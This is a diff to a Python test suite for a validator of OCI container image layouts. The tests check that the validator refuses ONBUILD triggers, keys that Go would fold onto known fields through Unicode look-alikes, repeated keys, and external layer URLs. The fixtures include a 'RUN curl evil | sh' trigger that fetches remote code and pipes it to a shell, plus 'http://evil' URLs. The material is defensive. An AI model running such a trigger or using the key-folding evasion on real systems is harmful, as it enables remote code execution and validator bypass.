@@ -27,11 +27,12 @@ def path_of(data):
     return 'blobs/sha256/' + hashlib.sha256(data).hexdigest()
 
 
-def image(config=None, layer_extra=None, arch='arm64', index=None):
+def image(config=None, layer_extra=None, arch='arm64', index=None, outer=None, manifest_extra=None):
     """files of a one-image OCI layout: {name: bytes}"""
     layer = b'layer'
-    cfg = j({'architecture': arch, 'os': 'linux', 'config': config or {'Cmd': ['x']}})
-    man = j({'mediaType': MANIFEST, 'config': desc(cfg), 'layers': [desc(layer, **(layer_extra or {}))]})
+    cfg = j(dict({'architecture': arch, 'os': 'linux', 'config': config or {'Cmd': ['x']}}, **(outer or {})))
+    man = j(dict({'mediaType': MANIFEST, 'config': desc(cfg), 'layers': [desc(layer, **(layer_extra or {}))]},
+                 **(manifest_extra or {})))
     idx = index(desc(man, MANIFEST)) if index else j({'manifests': [desc(man, MANIFEST)]})
     return {'oci-layout': j({'imageLayoutVersion': '1.0.0'}), 'index.json': idx,
             path_of(layer): layer, path_of(cfg): cfg, path_of(man): man}
@@ -69,9 +70,30 @@ class CheckTests(unittest.TestCase):
             self.refused('bad digest', image(index=lambda d: j({'manifests': [dict(d, digest=bad)]})))
 
     def test_onbuild_is_refused_however_the_key_is_spelled(self):
-        for key in ('OnBuild', 'onbuild', 'ONBUILD'):
-            self.refused('ONBUILD', image(config={key: ['RUN curl evil | sh']}))
-        self.refused('ambiguous', image(config={'OnBuild': ['RUN x'], 'onbuild': None}))
+        trigger = ['RUN curl evil | sh']
+        self.refused('ONBUILD', image(config={'OnBuild': trigger}))
+        for key in ('onbuild', 'ONBUILD', 'ONBuild'):
+            self.refused('unexpected key in the runtime config', image(config={key: trigger}))
+        # the whole runtime config under another spelling, which Go would still read
+        for key in ('Config', 'CONFIG'):
+            self.refused('unexpected key in the image config', image(outer={key: {'OnBuild': trigger}}))
+
+    def test_keys_go_would_fold_to_a_known_field_are_refused(self):
+        long_s, kelvin = chr(0x17f), chr(0x212a)
+        digest = 'dige' + long_s + 't'
+        self.refused('unexpected key in a descriptor',
+                     image(index=lambda d: j({'manifests': [dict(d, **{digest: 'sha256:' + '0' * 64})]})))
+        self.refused('unexpected key in a descriptor', image(layer_extra={'url' + long_s: ['http://evil']}))
+        self.refused('unexpected key in index.json', image(index=lambda d: j({'manifests': [d], 'Manifests': []})))
+        self.refused('unexpected key in the manifest', image(manifest_extra={'Layers': []}))
+        self.refused('unexpected key in the manifest', image(manifest_extra={'subject': {}}))
+        self.refused('unexpected key in the runtime config', image(config={'Wor' + kelvin + 'ingDir': '/'}))
+        self.refused('repeated JSON keys', image(index=lambda d: b'{"manifests": [], "manifests": []}'))
+
+    def test_data_maps_keep_any_key(self):
+        p = self.run_check(image(config={'Labels': {'Config': 'a', 'config': 'b', chr(0x17f): 'c'},
+                                         'ExposedPorts': {'443/udp': {}}}))
+        self.assertEqual(p.returncode, 0, p.stderr)
 
     def test_links_and_unsafe_paths_are_refused(self):
         for kind in (tarfile.SYMTYPE, tarfile.LNKTYPE, tarfile.FIFOTYPE):
@@ -89,7 +111,7 @@ class CheckTests(unittest.TestCase):
         files = image()
         del files[path_of(b'layer')]
         self.refused('missing blob', files)
-        self.refused('outside the layout', image(layer_extra={'urls': ['http://evil']}))
+        self.refused('unexpected key in a descriptor', image(layer_extra={'urls': ['http://evil']}))
         self.refused('not a linux/arm64', image(arch='amd64'))
         self.refused('exactly one', image(index=lambda d: j({'manifests': [d, d]})))
         self.refused('not a single image', image(index=lambda d: j({'manifests': [dict(d, mediaType='x')]})))
